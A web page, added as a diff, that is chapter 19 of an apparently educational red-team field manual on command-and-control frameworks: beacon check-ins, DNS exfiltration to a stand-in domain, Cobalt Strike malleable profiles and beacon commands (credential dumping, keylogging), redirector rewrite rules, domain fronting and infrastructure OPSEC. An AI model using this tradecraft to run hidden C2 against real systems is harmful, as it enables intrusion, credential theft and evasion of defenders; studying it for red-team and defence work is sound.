@@ -1,0 +1,491 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>C2 Frameworks & Infrastructure · Malek Abbes</title>
+<meta name="description" content="Cobalt Strike, Sliver, Mythic, Havoc, malleable profiles, redirectors, domain fronting.">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' fill='%23d23c33'/%3E%3Ctext x='16' y='23' font-family='Georgia,serif' font-size='20' fill='%23f4f1e8' text-anchor='middle'%3ER%3C/text%3E%3C/svg%3E">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/style.css">
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<div id="progress"></div>
+<header class="topbar">
+  <a class="brand" href="index.html">RING3 <span class="arrow">&#8594;</span> RING0</a>
+  <nav class="topnav">
+    <a href="index.html">Contents</a>
+    <a href="glossary.html">Glossary</a>
+    <a href="resources.html">Resources</a>
+    <a href="https://xmalekk.github.io/">Portfolio</a>
+    <a href="https://github.com/xMalekk/windows-internals">Source</a>
+  </nav>
+</header>
+<div class="layout">
+<aside class="rail-left"><div class="rail-head">Field Manual &middot; Contents</div><div class="rail-part">Begin Here</div><ul><li><a href="00-introduction.html"><span class="n">00</span><span>Introduction: The Descent</span></a></li></ul><div class="rail-part">Part I · Foundations</div><ul><li><a href="01-windows-architecture.html"><span class="n">01</span><span>Windows Architecture</span></a></li><li><a href="02-processes-threads-memory.html"><span class="n">02</span><span>Processes, Threads &amp; Memory</span></a></li><li><a href="03-pe-format.html"><span class="n">03</span><span>The PE Format</span></a></li><li><a href="04-dlls-and-loading.html"><span class="n">04</span><span>DLLs &amp; The Loader</span></a></li><li><a href="05-windows-apis-and-syscalls.html"><span class="n">05</span><span>Windows APIs &amp; The Syscall Path</span></a></li></ul><div class="rail-part">Part II · The Defensive Landscape</div><ul><li><a href="06-edr-architecture.html"><span class="n">06</span><span>EDR Architecture</span></a></li><li><a href="07-user-mode-hooks.html"><span class="n">07</span><span>User-Mode Hooking</span></a></li><li><a href="08-kernel-defenses.html"><span class="n">08</span><span>Kernel-Mode Defenses</span></a></li><li><a href="09-etw.html"><span class="n">09</span><span>ETW (Event Tracing for Windows)</span></a></li><li><a href="10-amsi.html"><span class="n">10</span><span>AMSI &amp; Script-Level Defenses</span></a></li></ul><div class="rail-part">Part III · Offensive Tradecraft</div><ul><li><a href="11-shellcode-and-loaders.html"><span class="n">11</span><span>Shellcode &amp; Loaders</span></a></li><li><a href="12-process-injection.html"><span class="n">12</span><span>Process Injection</span></a></li><li><a href="13-module-stomping.html"><span class="n">13</span><span>Module Stomping &amp; DLL Hollowing</span></a></li><li><a href="14-syscalls.html"><span class="n">14</span><span>Direct &amp; Indirect Syscalls</span></a></li><li><a href="15-unhooking.html"><span class="n">15</span><span>Unhooking Techniques</span></a></li><li><a href="16-call-stack-spoofing.html"><span class="n">16</span><span>Call Stack Spoofing</span></a></li><li><a href="17-sleep-obfuscation.html"><span class="n">17</span><span>Sleep Obfuscation</span></a></li><li><a href="18-amsi-etw-bypass.html"><span class="n">18</span><span>AMSI &amp; ETW Bypasses</span></a></li><li><a href="19-c2-frameworks.html" class="active"><span class="n">19</span><span>C2 Frameworks &amp; Infrastructure</span></a></li></ul><div class="rail-part">Part IV · Delivery &amp; Post-Exploitation</div><ul><li><a href="20-initial-access.html"><span class="n">20</span><span>Initial Access &amp; Delivery</span></a></li><li><a href="21-post-exploitation.html"><span class="n">21</span><span>Post-Exploitation Tradecraft</span></a></li></ul><div class="rail-part">Part V · Exploit Development</div><ul><li><a href="22-exploit-dev-foundations.html"><span class="n">22</span><span>Exploit Development Foundations</span></a></li></ul><div class="rail-part">Reference</div><ul><li><a href="glossary.html"><span class="n">§</span><span>Glossary</span></a></li><li><a href="resources.html"><span class="n">§</span><span>Resources</span></a></li></ul></aside>
+<main id="main" class="chapter">
+  <nav class="lessonbar"><a href="18-amsi-etw-bypass.html">&#8592; AMSI &amp; ETW Bypasses</a><a href="20-initial-access.html">Initial Access &amp; Delivery &#8594;</a></nav>
+  <span class="kicker">Part III · OFFENSIVE TRADECRAFT · Chapter 19 &middot; 14 min read</span>
+  <h1>C2 Frameworks &amp; Infrastructure</h1>
+  <article class="prose">
+<h2 id="what-is-c2">What Is C2?</h2>
+<p>Command and Control (C2) is the communication channel between an attacker and compromised systems. The C2 server sends commands to implants (beacons/agents) running on victim machines, receives output, and manages the operation.</p>
+<div class="diagram"><div class="diagram-cap">C2 server fanning out to beacons</div><ul class="tree"><li><span class="t">C2 Server</span> <span class="d">attacker's control</span><ul><li><span class="t">Team server</span></li><li><span class="t">Listener(s)</span></li><li><span class="t">Operator GUI / CLI</span></li></ul></li></ul><div class="flow"><div class="node">Beacon<span class="ns">host 1</span></div><span class="arr">&#8594;</span><div class="node">Beacon<span class="ns">host 2</span></div><span class="arr">&#8594;</span><div class="node">Beacon<span class="ns">host 3</span></div><span class="arr">&#8594;</span><div class="node">Beacon<span class="ns">host 4</span></div></div><p style="font-size:12px;color:var(--faint);font-family:var(--mono);margin-top:6px">channels: HTTPS / DNS / SMB / …</p></div>
+
+<p>The C2 framework provides:</p>
+<ul>
+<li>Implant generation (compile beacons for target OS/arch)</li>
+<li>Listener management (what protocol/port to receive callbacks on)</li>
+<li>Task management (queue commands, receive results)</li>
+<li>Post-exploitation modules (credential dumping, lateral movement, pivoting)</li>
+<li>Logging and collaboration (multiple operators on one engagement)</li>
+</ul>
+<h2 id="beacon-architecture">Beacon Architecture</h2>
+<p>A beacon (also called implant or agent) is the payload running on the victim. Its lifecycle:</p>
+<div class="diagram"><div class="diagram-cap">Beacon lifecycle</div><ol style="font-size:14px;color:var(--body);margin:0 0 0 1.2em;line-height:1.6"><li>Initial execution (loader, phishing, exploit)</li><li>Connect to C2 and register (hostname, user, OS, PID)</li><li>Enter the sleep loop:</li></ol><div class="highlight"><pre><span class="k">while</span> (true) {
+    sleep(interval + jitter);
+    check_in_to_c2();
+    <span class="k">if</span> (tasks_available) {
+        task   = receive_task();
+        result = execute(task);
+        send_result(result);
+    }
+}</pre></div><ol start="4" style="font-size:14px;color:var(--body);margin:10px 0 0 1.2em;line-height:1.6"><li>Operator queues commands in the C2 GUI</li><li>Beacon picks them up on the next check-in</li><li>Executes and returns output</li></ol></div>
+
+<h3 id="sleep-and-jitter">Sleep and Jitter</h3>
+<p>The beacon doesn't maintain a persistent connection - it checks in periodically:</p>
+<div class="highlight"><pre><span></span><code>Sleep interval: 60 seconds
+Jitter: 25%
+
+Check-in times: 60s, 47s, 72s, 55s, 63s, ...
+</code></pre></div>
+
+<p><strong>Jitter</strong> randomizes the sleep interval so the traffic doesn't follow a perfectly regular pattern. Beaconing at exactly 60-second intervals is a telltale sign - jitter makes it look more like normal browsing.</p>
+<p><strong>Interactive mode</strong> (sleep 0): beacon maintains a persistent connection and responds immediately. Useful when you need real-time interaction (running a shell, debugging), but extremely noisy on the network.</p>
+<h3 id="staged-vs-stageless">Staged vs Stageless</h3>
+<p><strong>Staged:</strong></p>
+<div class="highlight"><pre><span></span><code>Loader (tiny, ~4 KB) → connects to C2 → downloads full beacon (~300 KB) → executes
+</code></pre></div>
+
+<ul>
+<li>Smaller initial payload (easier to deliver)</li>
+<li>Second stage download is a network indicator</li>
+<li>Stager shellcode is well-signatured</li>
+</ul>
+<p><strong>Stageless:</strong></p>
+<div class="highlight"><pre><span></span><code>Full beacon (~300 KB) → connects to C2 → ready
+</code></pre></div>
+
+<ul>
+<li>Larger payload (harder to deliver via some channels)</li>
+<li>No second download - one connection establishes the session</li>
+<li>Less network noise</li>
+</ul>
+<h2 id="communication-channels">Communication Channels</h2>
+<h3 id="httphttps">HTTP/HTTPS</h3>
+<p>The most common channel. Beacon makes HTTP requests that look like normal web traffic:</p>
+<div class="highlight"><pre><span></span><code>GET /updates/check?id=a3b2c1d0 HTTP/1.1
+Host: cdn-assets.legit-looking-domain.com
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) ...
+Cookie: session=&lt;encrypted_beacon_data&gt;
+
+HTTP/1.1 200 OK
+Content-Type: application/javascript
+&lt;encrypted_task_data_disguised_as_js&gt;
+</code></pre></div>
+
+<p>The C2 data is embedded in HTTP headers, cookies, URI parameters, or the response body - disguised as normal web content.</p>
+<p><strong>HTTPS</strong> adds TLS encryption, preventing network inspection of the payload. The defender sees only the connection metadata (destination IP, SNI hostname, certificate info), not the content.</p>
+<h3 id="dns">DNS</h3>
+<p>Beacon encodes data in DNS queries. Extremely slow but very hard to block - every network needs DNS.</p>
+<div class="highlight"><pre><span></span><code>Check-in:
+  Query: aGVsbG8.data.c2domain.com → TXT
+  Response: TXT "dGFzazogcnVuIHdob2FtaQ=="
+
+Data exfiltration:
+  Query: chunk1.b64data.exfil.c2domain.com → A
+  Query: chunk2.b64data.exfil.c2domain.com → A
+  ...
+</code></pre></div>
+
+<p>Data is encoded in subdomain labels (max 63 chars each, 253 total). Output is returned in TXT, A, or AAAA records. Throughput is extremely limited (~30 KB/s at best).</p>
+<p><strong>Detection:</strong> High volume of DNS queries to a single domain, unusual subdomain lengths, TXT record queries.</p>
+<h3 id="smb-named-pipes">SMB Named Pipes</h3>
+<p>For internal pivoting - beacons communicate over SMB named pipes instead of going to the internet:</p>
+<div class="diagram"><div class="diagram-cap">SMB pivoting - beacons chained over named pipes</div><div class="flow down"><div class="node">Internet</div><span class="arr">&#9660;</span><div class="node hl">Edge Beacon<span class="ns">HTTP/S to C2</span></div><span class="arr">&#9660;</span><div class="node">SMB named pipe</div><span class="arr">&#9660;</span><div class="node">Internal Beacon 1 &middot; 2 &middot; 3<span class="ns">no direct internet</span></div></div></div>
+
+<p>Only the edge beacon needs internet access. Internal beacons communicate through the edge beacon via SMB. This reduces the network footprint - only one machine talks to the C2.</p>
+<h3 id="tcp">TCP</h3>
+<p>Direct TCP connection between beacons (peer-to-peer). Similar use case to SMB but uses a raw TCP socket instead of named pipes. Less reliance on Windows SMB infrastructure.</p>
+<h3 id="other-channels">Other Channels</h3>
+<ul>
+<li><strong>DoH (DNS over HTTPS)</strong> - DNS queries wrapped in HTTPS, harder to inspect</li>
+<li><strong>WebSockets</strong> - persistent connection disguised as web traffic</li>
+<li><strong>ICMP</strong> - data in ICMP echo packets (very slow, rarely monitored)</li>
+<li><strong>Slack/Teams/Discord</strong> - abuse legitimate services as C2 channels. Beacon posts to a channel, C2 reads it and responds. Traffic goes to trusted Microsoft/Slack domains.</li>
+</ul>
+<h2 id="cobalt-strike">Cobalt Strike</h2>
+<p>The most widely used commercial C2 framework. Originally a legitimate red team tool, heavily abused by real threat actors.</p>
+<h3 id="architecture">Architecture</h3>
+<div class="diagram"><div class="diagram-cap">Cobalt Strike architecture</div><ul class="tree"><li><span class="t">Team Server (Linux)</span><ul><li><span class="t">Listeners</span> <span class="d">HTTP, HTTPS, DNS, SMB, TCP</span></li><li><span class="t">Beacon payloads</span> <span class="d">EXE, DLL, shellcode, PowerShell</span></li><li><span class="t">Post-exploitation modules</span></li><li><span class="t">Logging &amp; reporting</span></li></ul></li></ul><ul class="tree"><li><span class="t">Cobalt Strike Client (Java GUI)</span><ul><li><span class="t">Interact with beacons</span></li><li><span class="t">Visualise sessions</span></li><li><span class="t">Aggressor Script console</span></li><li><span class="t">Multiple operators &rarr; one team server</span></li></ul></li></ul></div>
+
+<h3 id="malleable-c2-profiles">Malleable C2 Profiles</h3>
+<p>The defining feature. Profiles customize every aspect of beacon traffic to mimic legitimate applications:</p>
+<div class="highlight"><pre><span></span><code># Example: make traffic look like Amazon browsing
+
+http-get {
+    set uri "/s/ref=nb_sb_noss_1/167-3294888-0262949/field-keywords=books";
+
+    client {
+        header "Accept" "*/*";
+        header "Host" "www.amazon.com";
+
+        metadata {
+            base64;
+            prepend "session-token=";
+            header "Cookie";
+        }
+    }
+
+    server {
+        header "Server" "Server";
+        header "x-amz-id-1" "THKUYEZKCKPGY5T42PZT";
+        header "x-amz-id-2" "a21yZ2xrNDNtdGRsa212bGV3YW85amZuZW9ydG5rZmRuZ2t";
+
+        output {
+            base64;
+            print;
+        }
+    }
+}
+
+http-post {
+    set uri "/N4215/adj/amzn.us.sr.iss";
+
+    client {
+        header "Accept" "*/*";
+        header "Content-Type" "text/xml";
+
+        id {
+            base64;
+            prepend "s_";
+            header "Cookie";
+        }
+
+        output {
+            base64;
+            print;
+        }
+    }
+}
+</code></pre></div>
+
+<p>The profile controls:</p>
+<ul>
+<li>URIs used for check-in and task retrieval</li>
+<li>HTTP headers and their values</li>
+<li>How data is encoded (base64, XOR, prepend/append strings)</li>
+<li>Where data is placed (cookie, header, body, URI parameter)</li>
+<li>Server response format</li>
+<li>TLS certificate settings</li>
+<li>Process injection settings</li>
+<li>Post-exploitation behavior</li>
+</ul>
+<h3 id="beacon-object-files-bofs">Beacon Object Files (BOFs)</h3>
+<p>Small compiled C programs that run inside the beacon process - no new process creation, no DLL loading:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// Example BOF: run whoami without spawning a process</span>
+<span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;windows.h&gt;</span>
+<span class="cp">#include</span><span class="w"> </span><span class="cpf">"beacon.h"</span>
+
+<span class="kt">void</span><span class="w"> </span><span class="nf">go</span><span class="p">(</span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">args</span><span class="p">,</span><span class="w"> </span><span class="kt">int</span><span class="w"> </span><span class="n">alen</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">DWORD</span><span class="w"> </span><span class="n">size</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">256</span><span class="p">;</span>
+<span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">username</span><span class="p">[</span><span class="mi">256</span><span class="p">];</span>
+<span class="w">    </span><span class="n">GetUserNameA</span><span class="p">(</span><span class="n">username</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">size</span><span class="p">);</span>
+<span class="w">    </span><span class="n">BeaconPrintf</span><span class="p">(</span><span class="n">CALLBACK_OUTPUT</span><span class="p">,</span><span class="w"> </span><span class="s">"User: %s"</span><span class="p">,</span><span class="w"> </span><span class="n">username</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p>BOFs are powerful because:</p>
+<ul>
+<li>Execute in the beacon's memory (no process creation event)</li>
+<li>No DLL loading (no image load event)</li>
+<li>Very small</li>
+<li>Can call Windows APIs directly</li>
+<li>Harder for EDR to detect than fork&amp;run (spawning sacrificial processes)</li>
+</ul>
+<h3 id="common-beacon-commands">Common Beacon Commands</h3>
+<div class="highlight"><pre><span></span><code>shell whoami               - run command in cmd.exe (creates process)
+run whoami                 - same as shell
+execute-assembly Rubeus.exe - load and run .NET assembly in memory
+inject &lt;pid&gt; &lt;shellcode&gt;   - inject shellcode into another process
+spawn                      - spawn a new beacon
+lateral psexec &lt;target&gt;    - move laterally via PsExec
+dcsync &lt;domain&gt; &lt;user&gt;     - DCSync via beacon
+hashdump                   - dump local SAM hashes
+logonpasswords             - run Mimikatz sekurlsa::logonpasswords
+keylogger                  - start keylogging
+screenshot                 - capture screen
+portscan                   - scan internal network
+socks 1080                 - start SOCKS proxy through beacon
+</code></pre></div>
+
+<h3 id="aggressor-script">Aggressor Script</h3>
+<p>Cobalt Strike's scripting language for automation:</p>
+<div class="highlight"><pre><span></span><code># Automatically run Seatbelt on new beacons
+on beacon_initial {
+    bexecute_assembly($1, "/path/to/Seatbelt.exe", "all");
+}
+</code></pre></div>
+
+<h2 id="sliver">Sliver</h2>
+<p>Open-source C2 written in Go. Modern alternative to Cobalt Strike.</p>
+<div class="highlight"><pre><span></span><code>Advantages over Cobalt Strike:
+  - Free and open source
+  - Cross-platform implants (Windows, Linux, macOS)
+  - Multiplayer support
+  - mTLS, WireGuard, HTTP/S, DNS communication
+  - Procedural C2 over HTTP (randomized URLs - no static profile to signature)
+  - Built-in armory (extension marketplace)
+  - Active development
+</code></pre></div>
+
+<p>Sliver generates unique implants per target - no two beacons have the same binary, making signature-based detection harder.</p>
+<h3 id="key-features">Key Features</h3>
+<div class="highlight"><pre><span></span><code>Implant types:
+  - Session mode (persistent connection)
+  - Beacon mode (periodic check-in like Cobalt Strike)
+
+Pivots:
+  - TCP
+  - Named pipes
+  - WireGuard VPN
+
+Built-in:
+  - Execute-assembly (.NET in memory)
+  - Sideload (DLL injection)
+  - SOCKS5 proxy
+  - Port forwarding
+  - Armory (community extensions)
+</code></pre></div>
+
+<h2 id="mythic">Mythic</h2>
+<p>Open-source C2 with a modular agent architecture. Each agent is a separate project.</p>
+<div class="diagram"><div class="diagram-cap">Mythic architecture</div><ul class="tree"><li><span class="t">Mythic Server</span> <span class="d">Docker containers</span><ul><li><span class="t">Main server</span> <span class="d">Python</span></li><li><span class="t">Database</span> <span class="d">PostgreSQL</span></li><li><span class="t">Message broker</span> <span class="d">RabbitMQ</span></li><li><span class="t">Agents</span> <span class="d">separate containers</span><ul><li><span class="t">Apollo</span> <span class="d">C#, Windows</span></li><li><span class="t">Athena</span> <span class="d">C#, cross-platform</span></li><li><span class="t">Merlin</span> <span class="d">Go, cross-platform</span></li><li><span class="t">Poseidon</span> <span class="d">Go, macOS/Linux</span></li><li><span class="t">… community agents</span></li></ul></li><li><span class="t">C2 Profiles</span> <span class="d">separate containers</span><ul><li><span class="t">HTTP</span></li><li><span class="t">WebSocket</span></li><li><span class="t">… custom</span></li></ul></li></ul></li></ul></div>
+
+<p>Mythic's strength is modularity - agents and C2 profiles are independent. You can write a custom agent in any language and plug it in.</p>
+<h3 id="web-ui">Web UI</h3>
+<p>Mythic has a modern web interface (not a Java GUI like Cobalt Strike):</p>
+<ul>
+<li>Real-time callback tracking</li>
+<li>File browser on compromised hosts</li>
+<li>Process listing</li>
+<li>Task history with full I/O</li>
+<li>Credential storage</li>
+<li>MITRE ATT&amp;CK mapping for operations</li>
+</ul>
+<h2 id="havoc">Havoc</h2>
+<p>Open-source C2 written in C/C++ and Go, designed as a modern Cobalt Strike alternative.</p>
+<div class="highlight"><pre><span></span><code>Features:
+  - Demon agent (C, Windows - focused on EDR evasion)
+  - Sleep obfuscation (Ekko-style)
+  - Indirect syscalls
+  - Return address spoofing
+  - Module stomping
+  - BOF support
+  - Token vault (manage stolen tokens)
+  - .NET inline execution
+  - SOCKS5 proxy
+  - Qt5 GUI client
+</code></pre></div>
+
+<p>Havoc's Demon agent has evasion features built in that would require additional tooling in Cobalt Strike.</p>
+<h2 id="brute-ratel">Brute Ratel</h2>
+<p>Commercial C2 designed specifically for EDR evasion. It is marketed as a legitimate adversary simulation tool.</p>
+<div class="highlight"><pre><span></span><code>Key features:
+  - Badger agent (C, Windows)
+  - Syscall-based operation (no ntdll hooks triggered)
+  - Stack spoofing
+  - Sleep masking with encryption
+  - ETW patching
+  - AMSI bypass
+  - Multiple C2 channels (HTTP/S, DNS, DoH, SMB, TCP)
+  - Malleable profiles (called "C4 profiles")
+  - LDAP sentinel (automated AD reconnaissance)
+</code></pre></div>
+
+<p>Brute Ratel (BRc4) gained notoriety when cracked copies were found being used by real threat actors, forcing the developer to implement license verification.</p>
+<h2 id="c2-infrastructure">C2 Infrastructure</h2>
+<h3 id="redirectors">Redirectors</h3>
+<p>Never expose your C2 server directly. Use redirectors (proxies) between the victim and the C2:</p>
+<div class="diagram"><div class="diagram-cap">Redirectors hide the real C2</div><div class="flow"><div class="node">Victim</div><span class="arr">&#8594;</span><div class="node hl">Redirector<span class="ns">disposable proxy</span></div><span class="arr">&#8594;</span><div class="node">C2 Server</div></div><p style="font-size:13px;color:var(--muted);margin-top:8px">If the IR team traces the IP, they reach the redirector, not the C2. Burn it and spin up a new one.</p></div>
+
+<p><strong>Types:</strong></p>
+<ul>
+<li><strong>Dumb pipe</strong> - simple port forwarding (<code>socat</code>, <code>iptables</code>, cloud load balancer)</li>
+<li><strong>Smart redirector</strong> - Apache/Nginx with mod_rewrite rules that forward only C2 traffic and redirect everything else to a legitimate site</li>
+</ul>
+<div class="highlight"><pre><span></span><code><span class="c"># Apache mod_rewrite as smart redirector</span>
+<span class="nb">RewriteEngine</span><span class="w"> </span><span class="k">On</span>
+
+<span class="c"># Only forward requests matching the C2 profile's URI</span>
+<span class="nb">RewriteCond</span><span class="w"> </span>%{REQUEST_URI}<span class="w"> </span>^/updates/check.*$
+<span class="nb">RewriteRule</span><span class="w"> </span>^(.*)$<span class="w"> </span>https://real-c2-server.com$1<span class="w"> </span>[P]
+
+<span class="c"># Everything else goes to a legitimate clone</span>
+<span class="nb">RewriteRule</span><span class="w"> </span>^(.*)$<span class="w"> </span>https://www.microsoft.com$1<span class="w"> </span>[P]
+</code></pre></div>
+
+<p>If an IR team or sandbox browses to the redirector, they see Microsoft's website. Only traffic matching the beacon profile reaches the C2.</p>
+<h3 id="domain-fronting">Domain Fronting</h3>
+<p>Abuse CDN infrastructure to hide C2 traffic behind trusted domains:</p>
+<div class="highlight"><pre><span></span><code>Beacon sends:
+  TLS SNI: cdn.microsoft.com (or any domain on the same CDN)
+  Host header: your-c2-domain.azureedge.net
+
+Network inspection sees:
+  Connection to cdn.microsoft.com (trusted!)
+
+CDN routes based on Host header:
+  → your-c2-domain.azureedge.net → your C2 server
+</code></pre></div>
+
+<p>The TLS connection is to a trusted domain (Microsoft, Amazon, Google), but the CDN routes the request to your C2 based on the HTTP Host header inside the encrypted TLS tunnel.</p>
+<p><strong>Status:</strong> Most major CDNs (CloudFront, Azure CDN) have mitigated this by requiring the SNI and Host header to match. Some still work with specific configurations or lesser-known CDNs.</p>
+<h3 id="domain-categorization">Domain Categorization</h3>
+<p>Register a domain and get it categorized as a legitimate category (healthcare, technology, finance) so web proxies allow traffic to it:</p>
+<div class="highlight"><pre><span></span><code>Steps:
+  1. Register an expired/aged domain (domains with history are trusted more)
+  2. Set up a legitimate-looking website
+  3. Submit to categorization services (Bluecoat, McAfee, Palo Alto)
+  4. Wait for categorization
+  5. Use as C2 domain
+</code></pre></div>
+
+<p><strong>Expired domain hijacking:</strong> Buy expired domains that previously hosted legitimate content. They already have categorization, reputation, and backlinks.</p>
+<h3 id="https-certificates">HTTPS Certificates</h3>
+<p>Use legitimate HTTPS certificates for your C2 domains:</p>
+<div class="highlight"><pre><span></span><code><span class="c1"># Let's Encrypt (free, automated)</span>
+certbot<span class="w"> </span>certonly<span class="w"> </span>--standalone<span class="w"> </span>-d<span class="w"> </span>c2.yourdomain.com
+
+<span class="c1"># Use in Cobalt Strike</span>
+<span class="c1"># listeners → HTTPS → configure certificate</span>
+</code></pre></div>
+
+<p>Self-signed certificates are a red flag - legitimate sites use CA-signed certificates.</p>
+<h3 id="dns-c2-setup">DNS C2 Setup</h3>
+<div class="highlight"><pre><span></span><code>1. Register a domain (c2domain.com)
+2. Set NS records to point to your C2 server:
+   c2domain.com NS → your-c2-server-ip
+3. All DNS queries for *.c2domain.com now go to your server
+4. Beacon encodes data in subdomain queries
+5. C2 responds with data in DNS records
+</code></pre></div>
+
+<h3 id="infrastructure-segregation">Infrastructure Segregation</h3>
+<p>Separate your infrastructure by function:</p>
+<div class="diagram"><div class="diagram-cap">Separate infrastructure by function</div><ul class="tree"><li><span class="t">Short-haul C2 (HTTPS)</span> <span class="d">interactive ops &middot; higher discovery risk &middot; expendable</span></li><li><span class="t">Long-haul C2 (DNS)</span> <span class="d">low-and-slow persistence &middot; survives IR of the HTTP C2</span></li><li><span class="t">Staging server</span> <span class="d">hosts initial payloads &middot; separate from C2</span></li><li><span class="t">Redirectors</span> <span class="d">one per channel (HTTP, DNS) &middot; burned and replaced as needed</span></li></ul></div>
+
+<h3 id="operational-security-opsec">Operational Security (OPSEC)</h3>
+<div class="highlight"><pre><span></span><code>DO:
+  ✓ Use redirectors - never expose C2 directly
+  ✓ Use separate domains for staging and C2
+  ✓ Use valid HTTPS certificates
+  ✓ Categorize domains before use
+  ✓ Match malleable profiles to the target environment
+  ✓ Use jitter (never exact intervals)
+  ✓ Kill beacons when done - don't leave them running
+  ✓ Log everything for your report
+
+DON'T:
+  ✗ Reuse infrastructure across engagements
+  ✗ Use default profiles (they're signatured)
+  ✗ Use default ports (4444, 8080)
+  ✗ Use self-signed certificates
+  ✗ Connect to C2 from your personal IP
+  ✗ Use sleep 0 (interactive) for extended periods
+  ✗ Run noisy tools (nmap, BloodHound) without discussing with the client
+</code></pre></div>
+
+<hr />
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ol>
+<li>C2 frameworks manage implants via periodic check-ins - sleep + jitter determines the callback pattern</li>
+<li>Cobalt Strike's malleable C2 profiles customize traffic to mimic legitimate applications - default profiles are signatured</li>
+<li>BOFs execute in-process without creating new processes or loading DLLs - stealthier than fork&amp;run</li>
+<li>Sliver and Mythic are capable open-source alternatives with different architectural approaches</li>
+<li>Redirectors protect C2 servers - only matching traffic is forwarded, everything else hits a decoy</li>
+<li>Domain fronting hides C2 behind trusted CDN domains (partially mitigated on major CDNs)</li>
+<li>Infrastructure segregation (short-haul, long-haul, staging) prevents total compromise when one channel is burned</li>
+</ol>
+  </article>
+  <nav class="pager"><a class="prev" href="18-amsi-etw-bypass.html"><span class="dir">&#8592; Previous</span><span class="ttl">AMSI &amp; ETW Bypasses</span></a><a class="next" href="20-initial-access.html"><span class="dir">Next &#8594;</span><span class="ttl">Initial Access &amp; Delivery</span></a></nav>
+</main>
+<aside class="rail-right"><div class="label">On this page</div><nav><a href="#what-is-c2" class="h2">What Is C2?</a>
+<a href="#beacon-architecture" class="h2">Beacon Architecture</a>
+<a href="#sleep-and-jitter" class="h3">Sleep and Jitter</a>
+<a href="#staged-vs-stageless" class="h3">Staged vs Stageless</a>
+<a href="#communication-channels" class="h2">Communication Channels</a>
+<a href="#httphttps" class="h3">HTTP/HTTPS</a>
+<a href="#dns" class="h3">DNS</a>
+<a href="#smb-named-pipes" class="h3">SMB Named Pipes</a>
+<a href="#tcp" class="h3">TCP</a>
+<a href="#other-channels" class="h3">Other Channels</a>
+<a href="#cobalt-strike" class="h2">Cobalt Strike</a>
+<a href="#architecture" class="h3">Architecture</a>
+<a href="#malleable-c2-profiles" class="h3">Malleable C2 Profiles</a>
+<a href="#beacon-object-files-bofs" class="h3">Beacon Object Files (BOFs)</a>
+<a href="#common-beacon-commands" class="h3">Common Beacon Commands</a>
+<a href="#aggressor-script" class="h3">Aggressor Script</a>
+<a href="#sliver" class="h2">Sliver</a>
+<a href="#key-features" class="h3">Key Features</a>
+<a href="#mythic" class="h2">Mythic</a>
+<a href="#web-ui" class="h3">Web UI</a>
+<a href="#havoc" class="h2">Havoc</a>
+<a href="#brute-ratel" class="h2">Brute Ratel</a>
+<a href="#c2-infrastructure" class="h2">C2 Infrastructure</a>
+<a href="#redirectors" class="h3">Redirectors</a>
+<a href="#domain-fronting" class="h3">Domain Fronting</a>
+<a href="#domain-categorization" class="h3">Domain Categorization</a>
+<a href="#https-certificates" class="h3">HTTPS Certificates</a>
+<a href="#dns-c2-setup" class="h3">DNS C2 Setup</a>
+<a href="#infrastructure-segregation" class="h3">Infrastructure Segregation</a>
+<a href="#operational-security-opsec" class="h3">Operational Security (OPSEC)</a>
+<a href="#key-takeaways" class="h2">Key Takeaways</a></nav></aside>
+</div>
+<footer class="foot">
+  <span>&copy; 2026 Malek Abbes</span>
+  <span class="disclaimer">For authorised testing, lab study, and CTFs only. Run these techniques
+  only against systems you own or have written permission to test.</span>
+  <span><a href="https://github.com/xMalekk/windows-internals">Source on GitHub</a> &middot; <a href="https://xmalekk.github.io/">malekabbes.dev</a></span>
+</footer>
+<script>
+(function(){
+  var bar=document.getElementById('progress');
+  var main=document.getElementById('main');
+  function onScroll(){
+    if(bar){var h=document.documentElement;
+      var sc=h.scrollTop||document.body.scrollTop;
+      var max=(h.scrollHeight-h.clientHeight)||1;
+      bar.style.width=(sc/max*100)+'%';}
+  }
+  window.addEventListener('scroll',onScroll,{passive:true});onScroll();
+  // scrollspy for right rail + left rail
+  var links=[].slice.call(document.querySelectorAll('.rail-right nav a'));
+  var heads=links.map(function(a){return document.getElementById(a.getAttribute('href').slice(1));}).filter(Boolean);
+  if(heads.length){
+    var obs=new IntersectionObserver(function(es){
+      es.forEach(function(e){
+        if(e.isIntersecting){
+          links.forEach(function(l){l.classList.remove('active');});
+          var m=document.querySelector('.rail-right nav a[href="#'+e.target.id+'"]');
+          if(m)m.classList.add('active');
+        }});
+    },{rootMargin:'-10% 0px -75% 0px'});
+    heads.forEach(function(h){obs.observe(h);});
+  }
+})();
+</script>
+</body></html>
